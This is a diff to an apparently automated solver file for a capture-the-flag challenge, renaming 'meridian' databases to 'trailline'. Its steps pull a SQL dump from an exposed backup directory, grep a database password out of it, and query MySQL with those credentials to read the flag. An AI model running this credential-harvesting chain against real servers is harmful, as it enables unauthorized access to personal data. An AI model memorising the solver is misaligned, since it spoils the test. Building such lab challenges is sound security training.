@@ -28,21 +28,21 @@ solver:
     expect: '403'
   - name: Legacy backup directory is accessible
     command: curl -s http://{target.webserver}/backups/legacy/
-    expect: meridian_dump.sql
+    expect: trailline_dump.sql
   - name: SQL dump contains database credentials
-    command: curl -s http://{target.webserver}/backups/legacy/meridian_dump.sql | grep -o "M3r1d14n_App_2024#"
+    command: curl -s http://{target.webserver}/backups/legacy/trailline_dump.sql | grep -o "M3r1d14n_App_2024#"
     expect: M3r1d14n_App_2024#
   - name: MySQL is accessible with dump credentials
     command: mysql -h {target.dbserver} -u {cred.dbuser.user} -p'{cred.dbuser.pass}' -N -e 'SHOW DATABASES' 2>&1
-    expect: meridian_compliance
+    expect: trailline_compliance
   - name: HR and finance databases are permission-denied
-    command: mysql -h {target.dbserver} -u {cred.dbuser.user} -p'{cred.dbuser.pass}' -N -e 'SELECT * FROM meridian_hr.employees LIMIT 1' 2>&1
+    command: mysql -h {target.dbserver} -u {cred.dbuser.user} -p'{cred.dbuser.pass}' -N -e 'SELECT * FROM trailline_hr.employees LIMIT 1' 2>&1
     expect: denied
   - name: Data classifications table exists in compliance database
-    command: mysql -h {target.dbserver} -u {cred.dbuser.user} -p'{cred.dbuser.pass}' meridian_compliance -N -e 'SELECT classification, record_name FROM data_classifications WHERE classification="PII"' 2>&1
+    command: mysql -h {target.dbserver} -u {cred.dbuser.user} -p'{cred.dbuser.pass}' trailline_compliance -N -e 'SELECT classification, record_name FROM data_classifications WHERE classification="PII"' 2>&1
     expect: PII
   - name: Flag is in compliance_findings table
-    command: mysql -h {target.dbserver} -u {cred.dbuser.user} -p'{cred.dbuser.pass}' meridian_compliance -N -e 'SELECT finding_detail FROM compliance_findings WHERE severity="CRITICAL"' 2>&1
+    command: mysql -h {target.dbserver} -u {cred.dbuser.user} -p'{cred.dbuser.pass}' trailline_compliance -N -e 'SELECT finding_detail FROM compliance_findings WHERE severity="CRITICAL"' 2>&1
     expect: OCR{
 expected_flag_count: 1
 expected_flag: '{flag}'
